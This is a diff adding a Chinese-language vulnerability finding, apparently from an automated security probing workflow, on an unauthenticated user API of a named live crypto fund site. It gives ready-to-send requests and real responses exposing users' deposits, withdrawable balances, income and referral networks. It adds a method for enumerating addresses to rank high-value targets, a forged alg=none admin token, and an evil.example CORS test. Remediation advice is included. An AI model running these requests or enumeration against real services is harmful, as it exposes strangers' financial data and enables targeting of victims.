@@ -1,0 +1,303 @@
+# api.web3fund.top /api/user/{address}/** 零鉴权读取任意用户财务档案
+
+## 0. 一句话
+
+后端把「0x 钱包地址」当成唯一身份键，所有面向用户的只读接口都以路径参数取身份，
+**没有 Token、没有 Cookie、没有会话校验**。任意人给一个地址，就能读到该用户的
+入金明细（含链上 txHash）、可提现金额、待审核提现金额、收益流水、等级与下线网络。
+
+## 1. 前置条件
+
+- 目标：`https://api.web3fund.top`（`h5.web3fund.top` 只是静态壳，接口在 api 子域）
+- 无需账号 / Token / Cookie
+- 只需要一个 `0x` + 40 hex 的地址；地址来自链上记录、邀请链接或前端页面，属公开信息
+- 建议 `curl --noproxy '*'`，避免本地代理改写回包
+
+## 2. 用户主档（单点验证）
+
+```http
+GET /api/user/0x<ADDR> HTTP/1.1
+Host: api.web3fund.top
+Accept: application/json
+```
+
+实测（无任何认证头）：
+
+```json
+HTTP 200
+{
+  "totalEarned": "0",
+  "address": "0x2679…2621",
+  "remainingQuotaBNB": 1,
+  "level": 3,
+  "totalDeposited": "100000000000000000000",
+  "realizedProfitUSDT": "0",
+  "lpInfo": {"tier": "GE_90", "holdingDays": 142, "penaltyPercent": 0},
+  "totalDepositedBNB": "0",
+  "isOutLocked": false,
+  "deposits": [
+    {"userAddress": "0x2679…2621", "amount": 100000000000000000000, "cycleDays": 30,
+     "txHash": "manual_1785032220313_…", "status": "COMPLETED", "timestamp": "2026-07-26T10:17:00.492"},
+    {"userAddress": "0x2679…2621", "amount": 0,
+     "txHash": "0x5930993e…279a7", "amountUSDT": 500.000000000000000000,
+     "status": "COMPLETED", "timestamp": "2026-06-20T22:58:38"}
+  ],
+  "firstDepositUsdt": "0",
+  "referrer": null
+}
+```
+
+`totalDeposited` 单位为 wei（1e18 = 1 USDT）。
+
+## 3. 可提现 / 待审核金额（最能量化损失的一条）
+
+```http
+GET /api/user/0x<ADDR>/claimable?scope=wealth HTTP/1.1
+Host: api.web3fund.top
+```
+
+```json
+HTTP 200
+{
+  "pendingReleaseUsdtValue": "2.7958",
+  "pendingReviewReleaseUsdtValue": "94.6200",
+  "pendingReviewMeaaAmount": "0.0000",
+  "amount": "57.9975",
+  "meaAmount": "0.0000",
+  "meaaAmount": "0.0000",
+  "pendingReviewUsdtAmount": "94.6200",
+  "usdtAmount": "57.9975",
+  "scope": "wealth"
+}
+```
+
+读法：`amount`/`usdtAmount` 是已可提现，`pendingReview*` 是待审核出款，
+`pendingRelease*` 是待释放。三项相加即该用户当前对平台的应收。
+
+## 4. 入金明细（可与链上浏览器独立对账）
+
+```http
+GET /api/user/0x<ADDR>/deposits HTTP/1.1
+Host: api.web3fund.top
+```
+
+```json
+HTTP 200
+[
+  {"id": "3165e7a9-…", "userAddress": "0x2679…2621",
+   "amount": 100000000000000000000, "cycleDays": 30,
+   "txHash": "manual_1785032220313_…", "timestamp": "2026-07-26T10:17:00.492",
+   "amountUSDT": 100.000000000000000000, "isProcessed": true, "status": "COMPLETED"},
+  {"id": "99502b45-…", "userAddress": "0x2679…2621",
+   "amount": 0, "txHash": "0x5930993ecbb6f196db74cd6e9d23638c733dd17cf5bad228ef08b0244c9279a7",
+   "timestamp": "2026-06-20T22:58:38", "amountUSDT": 500.000000000000000000,
+   "status": "COMPLETED"}
+]
+```
+
+`txHash` 以 `manual_` 开头的是后台人工补单（含毫秒时间戳 + uuid），
+`0x…` 的是真实链上交易，可直接到 BSC 浏览器核对金额与收款地址。
+
+## 5. 下线关系与团队财富
+
+```http
+GET /api/user/0x<ADDR>/referral-tree
+GET /api/user/0x<ADDR>/network
+GET /api/user/0x<ADDR>/power
+```
+
+```json
+{"referrals": [], "address": "0x2679…2621"}                 // referral-tree
+```
+
+```json
+{"exchangeRate": 600, "totalDeposited": 0, "totalPeople": 0} // network
+```
+
+```json
+{"basePower": "0", "level": 3, "myBasePower": "0", "realLpEquity": "0"} // power
+```
+
+`referrals[]` 里每个地址都是新的验证入口，可递归扩散出整个团队的真实身份与资金规模。
+
+## 6. 收益流水
+
+前端 H5 bundle 里的调用形态：
+
+```http
+GET /api/user/0x<ADDR>/wealth-income?page=1&limit=20 HTTP/1.1
+Host: api.web3fund.top
+```
+
+同一套 `/api/user/{address}` 前缀，无鉴权；`page/limit` 可翻页批量导出验证流水。
+本次实测 `total=320`，`summary` 给出已领取/待发放/待审三类汇总
+（claimedUsdtValue=13.4178、pendingUsdtValue=63.0485、pendingReviewUsdtValue=188.1461）。
+
+## 7. 判据
+
+命中需同时满足：
+
+1. HTTP 200，`content-type` 为 JSON（不是 HTML 静态壳、不是 CDN catch-all）；
+2. 返回体是业务 JSON，字段名与前端页面一致（address/totalDeposited/level/claimable…）；
+3. **对账**：拿该地址在前端「我的 / 财富」页面上显示的余额、等级、入金笔数比对一致，
+   证明数据是真实用户档案而非测试种子数据；
+4. **负控**：换一个零资产地址，主档应回 `level=0 / totalDeposited="0" / deposits=[]`，
+   证明身份确实由路径地址决定（换地址换数据）；
+5. **鉴权头忽略**：加 `Authorization: Bearer junk.junk.junk` 后响应体 sha256 与匿名请求逐字节一致
+   （详见 §12）。这一条把「匿名可读」升级为「鉴权根本不存在」。
+
+## 8. 地址枚举
+
+不需要凭据强度验证：
+
+- `referral-tree` 的 `referrals[]`、`network` 的团队数据给出下游地址；
+- `deposits[]` 里的 `userAddress` 给出上游；
+- H5 页面的邀请链接 / 分享链接直接带地址；
+- 链上浏览器的 `Transfer` 记录筛出与平台合约交互的地址。
+
+按 1 请求/秒 递归一层即可得到成规模的活跃用户名单，再逐个读 `claimable` 排出高价值目标。
+
+## 9. 常见失败原因 / 边界
+
+- **打到 `h5.web3fund.top`**：返回 HTML/404，必须换 `api.web3fund.top`。
+- **401/403**：该子路径被单独加了鉴权，退到 `/api/user/{addr}` 主档或 `/claimable` 再试。
+- **404**：路径改名 —— 去 H5 bundle 里 `grep '/api/user'` 找新路径与参数名。
+- **405**：方法不对；该族只受 GET（POST/PUT/PATCH 一律 405），不代表路径不存在。
+- **200 但正文是 HTML 或空对象**：打到了静态壳 / CDN catch-all，检查 `content-type`。
+- **本地代理**：TLS 重置或回包被替换 → 加 `--noproxy '*'`。
+- **别混淆 `/api/admin/**`**：实测 `/api/admin/users`、`/api/admin/deposits`、
+  `/api/admin/wealth-income`、`/api/admin/dashboard/stats` 等全部 `401 len=0`（另一套后台鉴权，尚未突破）。
+  admin 侧 401 不代表用户侧已修，反之亦然。
+- **加垃圾 token 反而 401**：说明鉴权真的存在，只是匿名策略放行了部分路径，结论降级为「匿名可读」。
+- **换地址返回值不变**：身份可能绑在 Cookie/IP/session 上，路径地址无效，不是本漏洞。
+
+## 10. 影响分层（写报告时别混）
+
+- **实锤**：任意地址的用户主档、入金明细及 txHash、可提现/待审核金额、收益流水/收益汇总、下线关系
+  全部零鉴权可读，且有真实用户数据与前端展示互相对照。
+- **未验证**：这些数据能否直接用于接管账号或构造提现（提现签名接口另有 finding），
+  本条只证明「读取面完全敞开」。
+
+## 11. 修复建议
+
+- 所有 `/api/user/**` 改为从会话/Token 解析身份，路径中的 address 仅作为校验目标，
+  必须与 token 主体一致，否则 403；
+- 对同一来源的批量地址读取加频率与审计（正常用户不会逐地址拉 claimable）；
+- 下线关系/团队数据改为仅返回聚合值，不回传下游地址明文；
+- 公开可读的字段（如等级）如业务必需，需与财务字段彻底拆开，不能同接口返回。
+
+## 12. 双号对照：把「没带 token 也能读」证成「鉴权不存在」（finding#220 补充实证）
+
+单看「无 Authorization 返回 200」只能说明匿名可读，容易被反驳为「服务端把无效 token
+降级成匿名」或「读到的是公开展示数据」。按下面四步钉死，顺序别改：
+
+1. 选定目标地址 B（真实高净值用户，链上/前端可得的公开地址即可）与控制地址 A
+   （任意零资产地址，可临时生成）。
+2. B 主档匿名读 → 200，`level=3`、`totalDeposited=100000000000000000000`（100 USDT）、
+   `deposits[]` 含 `manual_…` 人工单与 `0x…` 链上单 txHash。
+3. 同一请求加垃圾 / 伪造 token，各打一次：
+   - `Authorization: Bearer junk.junk.junk`
+   - `Authorization: Bearer eyJhbGciOiJub25lIn0.eyJzdWIiOiJhZG1pbiIsInJvbGUiOiJBRE1JTiJ9.`
+     （`alg=none` 伪造 ADMIN）
+
+   两次均 200，且响应体 `body_sha256` 与第 2 步**完全相同**
+   （本次 len=1327、body_sha256=`0b2bb849cb26c69d`，三次逐字节一致）。
+   → 服务端根本没有解析 Authorization，不是「无效 token 被拒后降级」。
+4. 同一路径换 A：200，`level=0`、`totalDeposited="0"`、`deposits=[]`、
+   `lpInfo.tier=NO_DEPOSIT`。→ 身份 100% 由 URL 路径地址决定。
+
+**如何取得「B 本人视图」而不需要登录 B**：抓 h5 bundle（`/index.js`）`grep '/api/user'`，
+可确认前端所有 `/user/{address}` 请求都不附 Authorization、也不维护登录态。
+因此 A 号发出的请求与 B 自己浏览器发出的请求在字节层面等价，服务端回显即 B 的真实财务数据。
+这是替代「让对方登录截图」的可复现对照法。
+
+本次逐条请求/响应（含 body 与 body_sha256）落盘：
+`/opt/artex/data/tasks/245/i8737/http_probe_20261110_102612.jsonl`
+标签：`B_get_user_anon` / `B_get_user_bearer_junk` / `B_get_user_forged_admin_claim` /
+`A_get_user_anon` / `B_deposits_anon` / `B_claimable_anon` / `B_wealth_income_anon` /
+`B_power_anon` / `B_network_anon`。
+
+### 12.1 同批可读的子接口（均零鉴权）
+
+| 路径 | 关键字段 | 本次实测 |
+| --- | --- | --- |
+| `/api/user/{a}` | level/totalDeposited/deposits[]/lpInfo | 200，1327B（B）/406B（A） |
+| `/api/user/{a}/deposits` | amount/amountUSDT/txHash/status | 200，906B，2 条 COMPLETED |
+| `/api/user/{a}/claimable?scope=wealth` | amount/pendingReviewUsdtAmount | 200，amount=57.9975、待审=94.6200 |
+| `/api/user/{a}/wealth-income` | total/summary/rows[] | 200，8993B，total=320 |
+| `/api/user/{a}/rewards-summary` | staticPending/totalPending/totalClaimed/dynamicPending | 200，见 §13 |
+| `/api/user/{a}/power` | basePower/level/realLpEquity | 200 |
+| `/api/user/{a}/network` | exchangeRate/totalDeposited/totalPeople | 200 |
+| `/api/user/{a}/referral-tree` | referrals[] | 200 |
+
+### 12.2 反面判据（避免误报）
+
+- 加垃圾 token 返回 401/403 → 鉴权真的存在，结论降级为「匿名可读」，不要写「零鉴权」。
+- 换地址后返回值不变（仍是 B 的数据）→ 身份绑在 Cookie/IP/session，路径地址无效。
+- 换地址返回 404/500 → 地址格式或校验不通过，先换成 checksum 正确的大小写再试。
+- 只拿到 200 与空数组 → 可能是不存在的地址被默认建档，需再用真实活跃地址正面命中。
+
+## 13. rewards-summary：收益汇总端点（finding#710，task#198 补测）
+
+```http
+GET /api/user/0x<ADDR>/rewards-summary HTTP/1.1
+Host: api.web3fund.top
+Accept: application/json, text/plain, */*
+```
+
+不携带任何 Cookie / Authorization：
+
+```json
+HTTP 200
+{
+  "staticPending": "18842112031792169424",
+  "totalPending": "23948152952189612987",
+  "totalClaimed": "24054389162662288102",
+  "bizDate": "2026-11-11",
+  "dynamicPending": "5106040920397443563",
+  "updatedAt": 1794407493912
+}
+```
+
+字段读法：`staticPending` 静态待发、`dynamicPending` 动态待发、
+`totalPending` 两者合计、`totalClaimed` 历史已领，均为字符串型最小单位（1e18 = 1 单位）；
+`bizDate` 是结算业务日，`updatedAt` 是毫秒时间戳（快照时间）。
+
+三条交叉判据（可复现，缺一不可）：
+
+1. 换一个真实地址必须得到**不同**数值。本次第二地址 0xE69C…9d2 →
+   `totalPending=1602166602099705768199`、`totalClaimed=107402624719519488878`，
+   与第一地址完全不同 → 不是固定串、不是单条缓存。
+2. 负控地址 `0x1111111111111111111111111111111111111111` → 200 且
+   `staticPending/totalPending/totalClaimed/dynamicPending` 全为 `"0"` → 数据由路径 address 查库而来。
+3. 写方法反证（证明只是读面，别指望用它改收益）：
+   POST / PUT / PATCH `rewards-summary` 与 `wealth-income` 均回 **405 Method Not Allowed**（165B/163B），
+   同族 `auto-reinvest` 全方法 **404**（154B）。→ 该族仅暴露 GET。
+
+同一路径的 `wealth-income` 同地址无认证亦 200：
+`{"address":"0xE701…0b4","page":1,"limit":20,"total":0,"totalPages":0,"dataSource":"legacy_reward_tables","summary":{…},"rows":[],"releasePlans":[]}`。
+注意 `total=0` 只表示该页无流水行，`summary` 仍是真实汇总 —— 不要因为 rows 空就判为假。
+
+## 14. CORS 观测与「别夸大」边界
+
+带任意 Origin 时该族响应会逐字反射并允许凭据：
+
+```http
+GET /api/user/0x<ADDR>/rewards-summary HTTP/1.1
+Host: api.web3fund.top
+Origin: https://evil.example
+```
+
+```http
+HTTP/1.1 200
+access-control-allow-origin: https://evil.example
+access-control-allow-credentials: true
+```
+
+**写法边界（重要）**：`ACAC: true` 只对 Cookie/Session 凭据有意义，而本 API 实测
+`Set-Cookie` 为零、前端也不维护登录态（见负向情报
+`cors-reflect-acac-true-no-cookie-session-negative`）。因此：
+
+- 可以写：CORS 反射使任意站点可在浏览器侧用 `fetch()` 直接读取这些**本来就无需凭据**的数据；
+- 不能写：「可窃取已登录用户的会话数据 / 可凭证化跨域读」——没有会话可被携带，属夸大。
+- 该 CORS 是次要观察，实质影响仍来自「鉴权不存在」本身（curl 一样能读，无需任何浏览器）。
